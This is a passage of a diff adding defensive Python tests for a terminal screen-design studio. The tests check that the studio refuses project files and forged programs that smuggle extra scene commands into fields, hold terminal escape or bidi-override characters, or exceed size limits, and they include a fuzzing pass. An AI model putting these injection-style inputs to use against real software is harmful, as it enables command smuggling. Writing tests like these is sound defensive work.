+        ('data-feed-op', piece(1, data={'feeds': [dict(feed, op='label')]}), None, ['live data', '`op`']),
+        ('data-hidden', piece(1, data={'hidden': [SMUGGLED]}), None, ['hidden']),
+        ('data-focus', piece(1, data={'focus': SMUGGLED}), None, ['focus']),
+        ('data-unknown', piece(1, data={'commands': [SMUGGLED]}), None, ['data', '`commands`']),
+        ('data-duplicate', None, ('"source": "clock"', '"source": "clock", "source": "walk"'), ['Duplicate']),
+        ('parts-object', piece(0, parts=SMUGGLED), None, ['parts', 'not a list']),
+        ('parts-array', piece(0, parts=[[SMUGGLED]]), None, ['part', 'not an object']),
+        ('parts-nested', piece(0, parts=[dict(part, width=SMUGGLED)]), None, ['`width`', 'command']),
+        ('parts-unknown', piece(0, parts=[dict(part, commands=[SMUGGLED])]), None, ['`commands`', 'label']),
+        ('parts-resource-parent', piece(0, parts=[{'op': 'paint', 'id': 'title-p', 'parent': 'title', 'kind': 'solid'}]), None,
+         ['`parent`', 'paint']),
+        ('parts-schedule', piece(0, parts=[SMUGGLED]), None, ['schedule']),
+        ('parts-duplicate', piece(0, parts=[part]), ('"text": "x"}', '"text": "x", "text": "y"}'), ['Duplicate']),
+        ('commands-object', lambda d: d.update(commands=SMUGGLED), None, ['commands', 'not a list']),
+        ('commands-array', lambda d: d.update(commands=[[SMUGGLED]]), None, ['command', 'not an object']),
+        ('commands-nested', lambda d: d['commands'].append(dict(paint, solid=SMUGGLED)), None, ['`solid`', 'command']),
+        ('commands-unknown', lambda d: d['commands'].append(dict(paint, commands=[SMUGGLED])), None, ['`commands`', 'paint']),
+        ('commands-parent', lambda d: d['commands'].append(dict(paint, parent='title')), None, ['`parent`', 'paint']),
+        ('commands-duplicate', None, ('"kind": "solid"', '"kind": "solid", "kind": "field"'), ['Duplicate']),
+        ('commands-batch', lambda d: d['commands'].append({'op': 'batch', 'commands': [{'op': 'trigger', 'id': 9, 'commands': [SMUGGLED['command']]}]}),
+         None, ['command 2', 'batch', 'not a resource']),
+        ('commands-reset', lambda d: d['commands'].append({'op': 'reset'}), None, ['command 2', 'reset', 'not a resource']),
+        ('commands-time', lambda d: d['commands'].append({'op': 'time', 'us': 1}), None, ['command 2', 'time', 'not a resource']),
+        ('commands-text', lambda d: d['commands'].append({'op': 'text', 'text': 'x'}), None, ['command 2', 'text', 'not a resource']),
+        ('commands-define', lambda d: d['commands'].append({'op': 'define', 'path': '/x', 'value': 1}), None, ['command 2', 'define', 'not a resource']),
+        ('commands-remove', lambda d: d['commands'].append({'op': 'remove', 'id': 'title'}), None, ['command 2', 'remove', 'not a resource']),
+        ('commands-style-rule', lambda d: d['commands'].append({'op': 'style-rule', 'id': 'r1', 'style': {}}), None,
+         ['command 2', 'style-rule', 'not a resource']),
+        ('commands-place', lambda d: d['commands'].append({'op': 'place', 'id': 'pl', 'component': 'x'}), None, ['command 2', 'place', 'not a resource']),
+        ('commands-schedule-text-id', lambda d: d['commands'].append({'op': 'schedule', 'id': 'seven', 'atUs': 1, 'command': SMUGGLED['command']}),
+         None, ['command 2', 'schedule', 'not a resource']),
+        ('commands-schedule-no-id', lambda d: d['commands'].append({'op': 'schedule', 'atUs': 1, 'command': SMUGGLED['command']}), None,
+         ['command 2', 'schedule', 'not a resource']),
+        ('commands-element', lambda d: d['commands'].append({'op': 'label', 'id': 'loose', 'text': 'x'}), None, ['command 2', 'label', 'not a resource']),
+        ('note-escape', lambda d: d.update(note='before\x1b[2Jafter'), None, ['its note holds U+001B']),
+        ('note-bidi', lambda d: d.update(note='before\u202eafter'), None, ['its note holds U+202E']),
+        ('note-separator', lambda d: d.update(note='before\u2028after'), None, ['its note holds U+2028']),
+        ('sources-object', lambda d: d.update(sources={'id': 'paint1', 'from': 'x'}), None, ['sources', 'not a list']),
+        ('sources-array', lambda d: d.update(sources=[[SMUGGLED]]), None, ['source 1', 'not an object']),
+        ('sources-op', lambda d: d.update(sources=[{'id': 'paint1', 'from': 'x', 'op': 'label'}]), None, ['source 1', '`op`']),
+        ('sources-parent', lambda d: d.update(sources=[{'id': 'paint1', 'from': 'x', 'parent': 'title'}]), None, ['source 1', '`parent`']),
+        ('sources-nested', lambda d: d.update(sources=[{'id': 'paint1', 'from': SMUGGLED}]), None, ['source 1', '`from`', 'not text']),
+        ('sources-duplicate', None, ('"from": "plain"', '"from": "plain", "from": "again"'), ['Duplicate']),
+        # Each list past the most a file may hold: refused at once, not read entry by entry.
+        ('sources-many', lambda d: d.update(sources=[{'id': 'paint1', 'from': 'x'}] * 4097), None, ['more than 4096 sources']),
+        ('commands-many', lambda d: d.update(commands=[{'op': 'paint', 'id': f'p{k}', 'kind': 'solid'} for k in range(257)]), None,
+         ['more than 256 commands']),
+        # What the scene holds in all, its stock 32 triggers and 256 resources: refused when it loads.
+        ('rules-total', lambda d: [e.update(data={'rules': [{'do': 'hide', 'target': 'title'}] * 17}) for e in d['elements']], None,
+         ['34 rules in all', 'holds 32']),
+        ('resources-total', lambda d: (d.update(commands=[{'op': 'paint', 'id': f'p{k}', 'kind': 'solid'} for k in range(200)]),
+                                       d['elements'][0].update(parts=[{'op': 'paint', 'id': f'title-p{k}', 'kind': 'solid'} for k in range(57)])), None,
+         ['257 resources in all', 'holds 256']),
+        ('feeds-many', piece(1, data={'feeds': [feed] * 257}), None, ['more than 256 lists of live data']),
+        ('rules-many', piece(1, data={'rules': [{'do': 'hide', 'target': 'title'}] * 33}), None, ['more than 32 rules']),
+        ('hidden-many', piece(1, data={'hidden': ['title'] * 257}), None, ['more than 256 hidden parts']),
+    ]
+
+
+def project_members(work, source):
+    """Every member of a project file that the Studio copies into what it builds is read as what it must be, in a
+    project.json opened directly and in the project a program carries: a piece's fields, motion and data are objects
+    holding only their own members, its parts and the screen's commands are lists of commands of the scene's ops holding
+    only those ops' fields, and none holds another command. Each case is refused with its reason and nothing is
+    exported; a program carrying one is read from its scene commands instead, and what it smuggled reaches no export.
+    A rule's typed value is a number only when it is one in JSON: 'inf' is text."""
+    sys.path.insert(0, HERE)
+    import hostile
+    for name, change, text_change, says in member_cases():
+        document = hostile.project_file('Members', 'plain')
+        if change:
+            change(document)
+        text = json.dumps(document)
+        if text_change:
+            expect(text.count(text_change[0]) == 1, f'{name}: the text to change is not there once')
+            text = text.replace(text_change[0], text_change[1])
+        path = os.path.join(work, f'{name}.nocturne.json')
+        with open(path, 'w') as f:
+            f.write(text)
+        target = os.path.join(work, f'{name}-out')
+        run = studio(work, [path, '--export', target], name, expect_ok=False)
+        reason = run.stderr.strip()
+        expect(run.returncode == 1 and all(w in reason for w in says) and not os.path.exists(target),
+               f'{name}: not refused as it should be ({says}): {run.returncode} {reason}')
+        print(f'  refused, {name}: {reason.split(".nocturne.json: ", 1)[-1][:110]}')
+    # What the Studio writes itself is taken: a track, and rules whose typed value is text or a number.
+    document = hostile.project_file('Members', 'plain')
+    document['elements'][0]['motion'] = {'x': {'track': {'keys': [{'atUs': 0, 'value': 1}, {'atUs': 1000000, 'value': 5}]}}}
+    document['note'] = 'two lines\nof note'
+    document['elements'][1]['data']['rules'] = [{'when': 'activated', 'do': 'set', 'target': 'title', 'field': 'text', 'value': 'inf'},
+                                                {'when': 'activated', 'do': 'set', 'target': 'clock', 'field': 'tabStop', 'value': '12'}]
+    path = os.path.join(work, 'taken.nocturne.json')
+    with open(path, 'w') as f:
+        json.dump(document, f)
+    target = os.path.join(work, 'taken-out')
+    studio(work, [path, '--export', target], 'taken')
+    with open(os.path.join(target, 'scene.json')) as f:
+        steps = json.load(f)['steps']
+    sets = [c for t in steps if t.get('op') == 'trigger' for c in t['commands']]
+    expect({'op': 'label', 'id': 'title', 'text': 'inf'} in sets and {'op': 'label', 'id': 'clock', 'tabStop': 12} in sets,
+           f'the rules compile to other commands: {sets}')
+    with open(os.path.join(target, 'project.json')) as f:
+        expect(json.load(f).get('note') == 'two lines\nof note', 'a note of two lines was not kept')
+    print('  taken: a track, a note of two lines, a rule setting the text "inf" and one setting the number 12')
+    # A program carrying a project that smuggles a command, with the command in its scene too, as an export of that
+    # project once was: in a piece's fields, and as a batch among the screen's own commands. Neither opens from the
+    # project; the command is left out, said, and exported nowhere.
+    logs = os.path.join(work, 'logs')
+    studio(work, ['--sample', 'logs', '--export', logs], 'logs export')
+    with open(os.path.join(logs, 'python', 'main.py')) as f:
+        original = f.read()
+    with open(os.path.join(logs, 'project.json')) as f:
+        first = json.load(f)['elements'][0]['id']
+    smuggled = dict(SMUGGLED, command=dict(SMUGGLED['command'], parent=first))
+    batch = {'op': 'batch', 'commands': [{'op': 'trigger', 'id': 9, 'whenExpression': {'greaterThan': [{'time': 's'}, 90]},
+                                          'commands': [dict(SMUGGLED['command'], parent=first)]}]}
+
+    def in_fields(project):
+        project['elements'][0]['fields'] = [project['elements'][0]['fields'], smuggled]
+
+    def in_commands(project):
+        project['commands'].append(batch)
+    forgeries = [('fields', in_fields, f'\\"id\\":\\"{first}\\",\\"parent\\":\\"{first}__at\\"', smuggled, 'a schedule command'),
+                 ('commands', in_commands, '\\"id\\":\\"__layers\\"', batch, 'a batch command')]
+    for what, change, after, command, said in forgeries:
+        def forge(text):
+            project = json.loads(text)
+            change(project)
+            return json.dumps(project, separators=(',', ':'))
+        lines = forge_carry(original, forge).split('\n')
+        at = next(i for i, line in enumerate(lines) if after in line)
+        lines.insert(at + 1, '    "' + json.dumps(command, separators=(',', ':')).replace('"', '\\"') + ',"')
+        forged = os.path.join(work, f'smuggled-{what}.py')
+        with open(forged, 'w') as f:
+            f.write('\n'.join(lines))
+        target = os.path.join(work, f'smuggled-{what}-out')
+        run = studio(work, ['--import', forged, '--export', target], f'smuggled-{what}.py')
+        expect('opened as it was made' not in run.stdout and 'is not valid (' in run.stdout and said in run.stdout,
+               f'{what}: the forged program was opened from its project, or the command not named:\n{run.stdout}')
+        for root, _, files in os.walk(target):
+            for name in files:
+                with open(os.path.join(root, name), 'rb') as f:
+                    expect(b'SMUGGLED' not in f.read(), f'{what}: the smuggled command reached {os.path.relpath(os.path.join(root, name), target)}')
+        print(f'  a program carrying a command smuggled in its {what}: read from its scene commands, {said} left out and said, in no export')
+
+
+def scene_ops(work):
+    """Every op the scene registers, from `nocturne-studio --check-ops`: {op: (kind, places)}."""
+    run = subprocess.run([STUDIO, '--check-ops'], cwd=work, env=ENV, capture_output=True, text=True, timeout=60)
+    expect(run.returncode == 0, f'--check-ops: {run.stderr[-300:]}')
+    listed = {}
+    for line in run.stdout.split('\n'):
+        if line:
+            name, kind, places = line.split()
+            listed[name] = (kind, set() if places == 'none' else set(places.split(',')))
+    return listed
+
+
+def project_ops(work, source):
+    """Every op the scene registers, in every place a project holds a command: accepted in exactly the places ops.py
+    writes down for its kind (a resource among the screen's commands and a piece's parts, an element as a piece and
+    among its parts) and refused, naming it, everywhere else. The list of ops and kinds must be the one written down
+    in ops.py, so an op added to the SDK is noticed here before a project can hold it."""
+    sys.path.insert(0, HERE)
+    import hostile
+    import ops
+    listed = scene_ops(work)
+    written = {**{o: 'resource' for o in ops.RESOURCES}, **{o: 'element' for o in ops.ELEMENTS}, **{o: 'command' for o in ops.COMMANDS}}
+    kinds = {name: kind for name, (kind, _) in listed.items()}
+    expect(kinds == written, f'the scene registers ops other than ops.py writes down: new {sorted(set(kinds) - set(written))}, '
+                             f'gone {sorted(set(written) - set(kinds))}, of another kind '
+                             f'{sorted(n for n in set(kinds) & set(written) if kinds[n] != written[n])}')
+    checked = 0
+    for name, (kind, places) in sorted(listed.items()):
+        expect(places == ops.PLACES[kind], f'{name}, a {kind}, is held in {sorted(places)}, not {sorted(ops.PLACES[kind])}')
+        for place in ('commands', 'parts', 'pieces'):
+            document = hostile.project_file('Ops', 'plain')
+            document['commands'] = []
+            document.pop('sources')
+            if place == 'commands':
+                document['commands'] = [{'op': name, 'id': 'probe'}]
+            elif place == 'parts':
+                part = {'op': name, 'id': 'title-probe'}
+                if kind == 'element':
+                    part['parent'] = 'title'
+                document['elements'][0]['parts'] = [part]
+            else:
+                document['elements'][0].update(op=name, fields={})
+            path = os.path.join(work, f'op-{name}-{place}.nocturne.json')
+            with open(path, 'w') as f:
+                json.dump(document, f)
+            run = studio(work, [path, '--export', path + '-out'], f'{name} in {place}', expect_ok=False)
+            accepted = run.returncode == 0
+            expect(accepted == (place in places), f'{name} ({kind}) in {place}: {"accepted" if accepted else "refused"}: {run.stderr.strip()[-200:]}')
+            if not accepted:
+                expect(name in run.stderr, f'{name} in {place}: refused without naming the op: {run.stderr.strip()[-200:]}')
+            checked += 1
+    print(f'  {len(listed)} ops ({len(ops.RESOURCES)} resources, {len(ops.ELEMENTS)} elements, {len(ops.COMMANDS)} commands) in 3 places: '
+          f'{checked} projects, each accepted or refused as ops.py says')
+
+
+def stray_ops(steps, drawn):
+    """The ops of a compiled scene document that a project may not make: anything but what the screen draws (drawn),
+    the Studio's own defines under /studio/, its rule triggers (holding drawn ops, remove and focus) and focus."""
+    bad = []
+
+    def inside(value):
+        if isinstance(value, dict):
+            if 'op' in value:
+                bad.append(value['op'])
+            for v in value.values():
+                inside(v)
+        elif isinstance(value, list):
+            for v in value:
+                inside(v)
+
+    def members(command, skip=()):
+        for k, v in command.items():
+            if k != 'op' and k not in skip:
+                inside(v)
+    for step in steps:
+        op = step.get('op')
+        if op in drawn or op == 'focus' or (op == 'define' and str(step.get('path', '')).startswith('/studio/')):
+            members(step)
+        elif op == 'trigger' and step.get('source') == '/studio/rules':
+            members(step, ('commands',))
+            for command in step.get('commands', []):
+                if command.get('op') in drawn or command.get('op') in ('remove', 'focus'):
+                    members(command)
+                else:
+                    bad.append(command.get('op'))
+        else:
+            bad.append(op)
+    return bad
+
+
+def project_mutants(work, source):
+    """Valid projects mutated from fixed seeds (commands of every op of the scene added to the screen's commands and a
+    piece's parts; values replaced by commands and other values; members added, moved, renamed and dropped; lists
+    repeated) and opened: whatever a mutant opens as, its
+    compiled scene document holds only ops a project may make (stray_ops). Some go through a program's carried
+    project too. Deterministic: the same mutants every run."""
+    sys.path.insert(0, HERE)
+    import hostile
+    import ops
+    import random
+    drawn = ops.RESOURCES | ops.ELEMENTS
+    rnd = random.Random(20261201)
+    seeds = []
+    for name in SAMPLES:
+        out = os.path.join(work, f'seed-{name}')
+        studio(work, ['--sample', name, '--export', out], f'{name} export')
+        with open(os.path.join(out, 'project.json')) as f:
+            seeds.append(json.load(f))
+        with open(os.path.join(out, 'scene.json')) as f:
+            expect(not stray_ops(json.load(f)['steps'], drawn), f'{name}: the sample itself compiles to ops a project may not make')
+    late = {'op': 'label', 'id': 'zz9', 'parent': '__screen', 'text': 'INJ'}
+    values = [{'op': o} for o in sorted(ops.COMMANDS)] + [{'op': o, 'id': 'zz8', 'commands': [late], 'command': late} for o in sorted(ops.COMMANDS)]
+    values += [late, [late], 'x', '', 0, -1, 1e9, 0.5, True, None, [], {}, {'a': {'b': {'op': 'reset'}}}, '__screen', 'a' * 70,
+               {'expression': {'time': 'us'}}, {'track': {'keys': [{'atUs': 0, 'value': late}]}}]
+    keys = ['op', 'id', 'parent', 'commands', 'command', 'fields', 'parts', 'data', 'motion', 'rules', 'feeds', 'hidden', 'focus', 'value',
+            'field', 'target', 'source', 'when', 'do', 'from', 'x', 'width', 'name', 'note', 'feed', 'sources', 'story', 'seconds', 'text']
+
+    def paths(value, at=()):
+        yield at
+        if isinstance(value, dict):
+            for k in list(value):
+                yield from paths(value[k], at + (k,))
+        elif isinstance(value, list):
+            for i in range(len(value)):
+                yield from paths(value[i], at + (i,))
+
+    def get(value, at):
+        for k in at:
+            value = value[k]
+        return value
+
+    def mutate(document):
+        for _ in range(rnd.choice([1, 1, 2, 3])):
+            every = list(paths(document))
+            at = rnd.choice(every)
+            kind = rnd.randrange(8)
+            try:
+                if kind >= 6:
+                    # A command of any op of the scene, added where a project holds commands: the screen's own, or a
+                    # piece's parts.
+                    command = {'op': rnd.choice(sorted(ops.COMMANDS | ops.RESOURCES | ops.ELEMENTS))}
+                    if rnd.randrange(2):
+                        command.update(id='zz7', commands=[late], command=late)
+                    pieces = document.get('elements') or []
+                    if kind == 6 or not pieces or not isinstance(pieces, list) or not isinstance(pieces[0], dict):
+                        document.setdefault('commands', [])
+                        if isinstance(document['commands'], list):
+                            document['commands'].append(command)
+                    else:
+                        piece = rnd.choice([p for p in pieces if isinstance(p, dict)] or [{}])
+                        if isinstance(piece.get('parts', []), list):
+                            piece.setdefault('parts', []).append(dict(command, parent=piece.get('id', 'x')))
+                    continue
+                if kind == 0 and at:
+                    get(document, at[:-1])[at[-1]] = json.loads(json.dumps(rnd.choice(values)))
+                elif kind == 1:
+                    target = get(document, at)
+                    if isinstance(target, dict):
+                        target[rnd.choice(keys)] = json.loads(json.dumps(rnd.choice(values)))
+                    elif isinstance(target, list):
+                        target.insert(rnd.randrange(len(target) + 1), json.loads(json.dumps(rnd.choice(values))))
+                elif kind == 2 and at:
+                    to = rnd.choice(every)
+                    if to:
+                        get(document, to[:-1])[to[-1]] = json.loads(json.dumps(get(document, at)))
+                elif kind == 3 and at and isinstance(get(document, at[:-1]), dict):
+                    parent = get(document, at[:-1])
+                    parent[rnd.choice(keys)] = parent.pop(at[-1])
+                elif kind == 4 and at:
+                    del get(document, at[:-1])[at[-1]]
+                elif kind == 5:
+                    target = get(document, at)
+                    if isinstance(target, list) and target:
+                        target.extend(json.loads(json.dumps(target)) * rnd.choice([1, 3]))
+            except (KeyError, IndexError, TypeError):
+                pass
+    logs = os.path.join(work, 'seed-logs')
+    with open(os.path.join(logs, 'python', 'main.py')) as f:
+        program = f.read()
+    total = accepted = carried = 0
+    for k in range(300):
+        document = json.loads(json.dumps(rnd.choice(seeds)))
+        mutate(document)
+        text = json.dumps(document, ensure_ascii=False)
+        path = os.path.join(work, 'mutant.nocturne.json')
+        with open(path, 'w', encoding='utf-8') as f:
+            f.write(text)
+        out = os.path.join(work, f'mutant-{k}')
+        run = studio(work, [path, '--export', out], f'mutant {k}', expect_ok=False)
+        total += 1
+        if run.returncode == 0:
+            accepted += 1
+            with open(os.path.join(out, 'scene.json')) as f:
+                bad = stray_ops(json.load(f)['steps'], drawn)
+            expect(not bad, f'mutant {k} opened and compiled to {bad}: {text[:300]}')
+        shutil.rmtree(out, ignore_errors=True)
+        if k % 10 == 0:
+            # The same mutant as the project a program carries (its scene the logs sample's): what opens holds only
+            # what a project may make, whether from the carried project or from the scene commands.
+            forged = os.path.join(work, 'mutant.py')
+            with open(forged, 'w') as f:
+                f.write(forge_carry(program, lambda t, text=text: text if text != t else text + ' '))
+            out = os.path.join(work, f'mutant-{k}-carried')
+            run = studio(work, ['--import', forged, '--export', out], f'mutant {k} carried', expect_ok=False)
+            if run.returncode == 0:
+                carried += 1
+                with open(os.path.join(out, 'scene.json')) as f:
+                    bad = stray_ops(json.load(f)['steps'], drawn)
+                expect(not bad, f'mutant {k}, carried, opened and compiled to {bad}')
+            shutil.rmtree(out, ignore_errors=True)
+    expect(accepted >= 30, f'only {accepted} of {total} mutants opened: the check would say little')
+    print(f'  {total} mutants: {accepted} opened, each compiling to ops a project may make; {carried} of 30 carried ones imported, the same')
+
+
+def import_saves(work, source):
+    """What an import accepts, the Studio can save and open again: a program of 1,790 labels and 60 lists of live
+    data, as large as one scene transaction takes, imports; its export's project.json opens again; in a session it
+    saves to the library (Ctrl+S) without a refusal, undo answers, and the saved file opens again."""
+    lines = ['from nocturne.scene import Scene', 's = Scene()', 's.command(\'{"op":"box","id":"page","kind":"column"}\')']
+    lines += ['s.command(\'{"op":"label","id":"b%d","parent":"page","text":"x"}\')' % k for k in range(1790)]
+    live = ','.join('{"op":"label","id":"b%d","field":"text","source":"clock","format":"%%H","intervalUs":1000000}' % k for k in range(60))
+    lines.append("s.feeds('[" + live + "]')")
+    program = os.path.join(work, 'big.py')
+    with open(program, 'w') as f:
+        f.write('\n'.join(lines) + '\n')
+    out = os.path.join(work, 'big-out')
+    studio(work, ['--import', program, '--export', out], 'big.py')
+    studio(work, [os.path.join(out, 'project.json'), '--export', os.path.join(work, 'big-again')], 'big project.json opened again')
+    shelf = os.path.join(work, 'shelf')
+    script = os.path.join(work, 'save.script')
+    with open(script, 'w') as f:
+        f.write('\n'.join(['wait 300', 'key s ctrl', 'wait 500', 'dump save.cells', 'key z ctrl', 'wait 300', 'dump undo.cells']) + '\n')
+    run = subprocess.run([STUDIO, '--library', shelf, '--import', program, '--size', '170x50', '--script', script], cwd=work, env=ENV,
+                         capture_output=True, text=True, timeout=600)
+    expect(run.returncode == 0, f'the session failed: {run.stderr[-500:]}')
+    saved_status = screen(cells(os.path.join(work, 'save.cells'))).split('\n')[-1].strip()
+    undo_status = screen(cells(os.path.join(work, 'undo.cells'))).split('\n')[-1].strip()
+    expect('Could not' not in saved_status, f'saving the imported screen was refused: {saved_status}')
+    expect('Could not' not in undo_status, f'undo was refused: {undo_status}')
+    saved = [f for f in os.listdir(shelf) if f.endswith('.nocturne.json')] if os.path.isdir(shelf) else []
+    expect(len(saved) == 1, f'the library holds {saved}')
+    studio(work, [os.path.join(shelf, saved[0]), '--export', os.path.join(work, 'big-library')], 'the saved screen opened again')
+    print(f'  1,790 labels and 60 lists of live data: imported, saved ({saved_status[:60]}), undone, and opened again')
+
+
+def screen_bounds(work, source):
+    """One bound on a screen's size, for a project file and for an import alike: 4 to 4,000 columns, 2 to 2,000 rows
+    and at most 1,048,576 cells. Past it either is refused with the same reason; at it, both open. A number of a
+    project file past an int or outside its range (a place, a size, the colour story, the timeline length) is refused
+    with the member named, and so is an imported size of 3e9."""
+    sys.path.insert(0, HERE)
+    import hostile
+    sizes = [((12000, 6000), False), ((4000, 2000), False), ((1100, 1000), False), ((65535, 2), False), ((1024, 1024), True),
+             ((4000, 262), True), ((400, 120), True)]
+    for (columns, rows), opens in sizes:
+        document = hostile.project_file('Bounds', 'plain')
+        document['viewport'] = {'columns': columns, 'rows': rows}
+        path = os.path.join(work, f'p{columns}x{rows}.nocturne.json')
+        with open(path, 'w') as f:
+            json.dump(document, f)
+        program = os.path.join(work, f's{columns}x{rows}.py')
+        with open(program, 'w') as f:
+            f.write("S = '" + json.dumps({'size': [columns, rows], 'steps': [[{'op': 'label', 'id': 'a', 'text': 'x'}]]}) + "'\n")
+        for what, args in (('project.json', [path]), ('import', ['--import', program])):
+            target = os.path.join(work, f'{what}-{columns}x{rows}')
+            run = studio(work, args + ['--export', target], f'{what} {columns} x {rows}', expect_ok=opens)
+            if opens:
+                with open(os.path.join(target, 'project.json')) as f:
+                    viewport = json.load(f)['viewport']
+                expect(viewport == {'columns': columns, 'rows': rows}, f'{what} {columns} x {rows}: opened as {viewport}')
+            else:
+                expect(run.returncode == 1 and f'a screen of {columns} x {rows} is out of range' in run.stderr and '1048576 cells' in run.stderr,
+                       f'{what} {columns} x {rows}: not refused with the bound: {run.returncode} {run.stderr.strip()}')
+        print(f'  {columns} x {rows}: {"opens" if opens else "refused"}, as a project file and as an import')
+    # Numbers past an int, or outside what they may be, are refused, naming the member; none is cast.
+    numbers = [('x', lambda d: d['elements'][0].update(x=3e9), "piece title's x, 3e+09, is out of range"),
+               ('y', lambda d: d['elements'][0].update(y=-3e9), "piece title's y, -3e+09, is out of range"),
+               ('width', lambda d: d['elements'][0].update(width=1e100), "piece title's width, 1e+100, is out of range"),
+               ('columns', lambda d: d.update(viewport={'columns': 1e100, 'rows': 10}), 'a screen of 1e+100 x 10 is out of range'),
+               ('story', lambda d: d.update(story=1e100), 'its colour story, 1e+100, is out of range'),
+               ('story-negative', lambda d: d.update(story=-1), 'its colour story, -1, is out of range'),
+               ('seconds', lambda d: d.update(seconds=1e9), 'its timeline length, 1e+09 s, is out of range'),
+               ('seconds-short', lambda d: d.update(seconds=0.1), 'its timeline length, 0.1 s, is out of range')]
+    for name, change, says in numbers:
+        document = hostile.project_file('Bounds', 'plain')
+        change(document)
+        path = os.path.join(work, f'n-{name}.nocturne.json')
+        with open(path, 'w') as f:
+            json.dump(document, f)
+        run = studio(work, [path, '--export', os.path.join(work, f'n-{name}-out')], name, expect_ok=False)
+        expect(run.returncode == 1 and says in run.stderr, f'{name}: not refused as it should be ({says}): {run.returncode} {run.stderr.strip()}')
+    program = os.path.join(work, 'huge.py')
+    with open(program, 'w') as f:
+        f.write("S = '" + json.dumps({'size': [3e9, 10], 'steps': [[{'op': 'label', 'id': 'a', 'text': 'x'}]]}) + "'\n")
+    run = studio(work, ['--import', program, '--export', os.path.join(work, 'huge-out')], 'huge.py', expect_ok=False)
+    expect(run.returncode == 1 and 'a screen of 3e+09 x 10 is out of range' in run.stderr, f'an imported size of 3e9 was not refused: {run.stderr.strip()}')
+    print('  places, sizes, the viewport, the colour story and the timeline length past their range: refused, naming each')
+
+
+def library_names(work, source):
+    """Saving never replaces a different screen in the library: an imported program whose name is that of a saved
+    screen is saved beside it, under a numbered name, and saving it again keeps to that file."""
+    shelf = os.path.join(work, 'shelf')
+
+    def session(name, args, lines):
+        script = os.path.join(work, name + '.script')
+        with open(script, 'w') as f:
+            f.write('\n'.join(lines) + '\n')
+        run = subprocess.run([STUDIO, '--library', shelf] + args + ['--size', '170x50', '--script', script], cwd=work, env=ENV,
+                             capture_output=True, text=True, timeout=600)
+        expect(run.returncode == 0, f'{name}: {run.stderr[-500:]}')
+
+    session('first', [], ['wait 200', 'key /', 'text Label', 'key enter', 'wait 200', 'key s ctrl', 'wait 300', 'key n', 'wait 200'])
+    with open(os.path.join(shelf, 'untitled.nocturne.json')) as f:
+        first = f.read()
+    program = os.path.join(work, 'untitled.py')
+    shutil.copy(os.path.join(fixtures(source), 'hello.py'), program)
+    session('imported', ['--import', program], ['wait 300', 'key s ctrl', 'wait 300', 'key n', 'wait 200', 'key s ctrl', 'wait 300'])
+    with open(os.path.join(shelf, 'untitled.nocturne.json')) as f:
+        expect(f.read() == first, 'saving an imported screen of the same name replaced the screen in the library')
+    expect(os.path.exists(os.path.join(shelf, 'untitled-2.nocturne.json')), f'the imported screen was not saved beside it: {sorted(os.listdir(shelf))}')
+    expect(not os.path.exists(os.path.join(shelf, 'untitled-3.nocturne.json')), 'saving the imported screen again made a third file')
+    print(f'  the library holds {sorted(f for f in os.listdir(shelf) if f.endswith(".json") and f != "index.json")}: nothing replaced')
+
+
+def import_scale(work, source):
+    """The Studio's own reading is about linear, and keeps every part or refuses: a literal of 1,500 labels in one
+    stack imports in under 3 s with all 1,500 as parts, and so do 1,500 buttons with the focus given to one; 2,000, more than the scene takes in one transaction, are
+    refused with the scene's reason rather than opened without them. Elements nested deeper than the stage draws
+    are refused at once with the line, and as deep as it draws, imported."""
+    import time
+
+    def literal(name, commands):
+        path = os.path.join(work, name)
+        with open(path, 'w') as f:
+            f.write("S = '[" + ','.join(commands) + "]'\n")
+        return path
+
+    def stack(count):
+        return ['{"op":"box","id":"r","kind":"stack"}'] + ['{"op":"label","id":"a%d","parent":"r","text":"L%d"}' % (k, k) for k in range(count)]
+
+    def buttons(count):
+        # Buttons and the focus given to the last: the piece then has data, and compiling it reads which parts start
+        # hidden, once per piece, not once per part for every part.
+        return (['{"op":"box","id":"r","kind":"column"}'] + ['{"op":"button","id":"b%d","parent":"r","label":"x"}' % k for k in range(count)]
+                + ['{"op":"focus","id":"b%d"}' % (count - 1)])
+
+    def chain(depth):
+        return ['{"op":"panel","id":"r"}'] + ['{"op":"box","id":"b%d","parent":"%s","kind":"stack"}' % (k, 'r' if k == 0 else 'b%d' % (k - 1))
+                                             for k in range(depth)]
+    cases = [(literal('stack1500.py', stack(1500)), 1500, 3.0, None),
+             (literal('focus1500.py', buttons(1500)), 1500, 3.0, None),
+             (literal('stack2000.py', stack(2000)), None, 2.0, 'the scene refuses the screen it makes: $: JSON depth/token capacity'),
+             (literal('chain500.py', chain(500)), None, 2.0, 'chain500.py: line 1: elements nested more than 125 deep'),
+             (literal('chain125.py', chain(125)), 125, 5.0, None),
+             (literal('chain126.py', chain(126)), None, 2.0, 'chain126.py: line 1: elements nested more than 125 deep')]
+    for path, parts, bound, refusal in cases:
+        name = os.path.basename(path)
+        out = path + '-out'
+        started = time.monotonic()
+        run = studio(work, ['--import', path, '--export', out], name, expect_ok=refusal is None)
+        took = time.monotonic() - started
+        if refusal:
+            expect(run.returncode == 1 and refusal in run.stderr, f'{name}: {run.stderr.strip()}')
+            expect(not os.path.exists(os.path.join(out, 'project.json')), f'{name}: refused, yet exported')
+        else:
+            with open(os.path.join(out, 'project.json')) as f:
+                root = json.load(f)['elements'][0]
+            expect(len(root.get('parts', [])) == parts, f'{name}: its piece holds {len(root.get("parts", []))} parts, not {parts}')
+            if name.startswith('focus'):
+                expect(root.get('data', {}).get('focus') == 'b1499', f'{name}: the focus was not kept: {root.get("data")}')
+        expect(took < bound, f'{name} took {took:.2f} s, more than {bound:.0f} s')
+        print(f'  {name}: {"refused" if refusal else "imported with %d parts" % parts} in {took:.2f} s')
+
+
+def exported_for(work, name, change=None):
+    """A project of this name (and change of its document) exported: the export directory and the single files' slug."""
+    sys.path.insert(0, HERE)
+    import hostile
+    document = hostile.project_file(name, 'plain')
+    document['commands'] = []
+    if change:
+        change(document)
+    key = re.sub(r'[^A-Za-z0-9]+', '-', name).strip('-') or 'x'
+    path = os.path.join(work, f'names-{key}.nocturne.json')
+    with open(path, 'w', encoding='utf-8') as f:
+        json.dump(document, f, ensure_ascii=False)     # a DEL or any other character as itself, not as an escape
+    out = os.path.join(work, f'names-{key}-out')
+    studio(work, [path, '--export', out], name)
+    slug = next(f[:-2] for f in os.listdir(os.path.join(out, 'single')) if f.endswith('.c'))
+    return out, slug
+
+
+def export_names(work, source):
+    """What a project's name, labels and text can do to the files it exports, read as text and never built or run:
+    a name that is a line of Rust or Go (package main, mod nocturne_app;) leaves the single files as the others are, and a
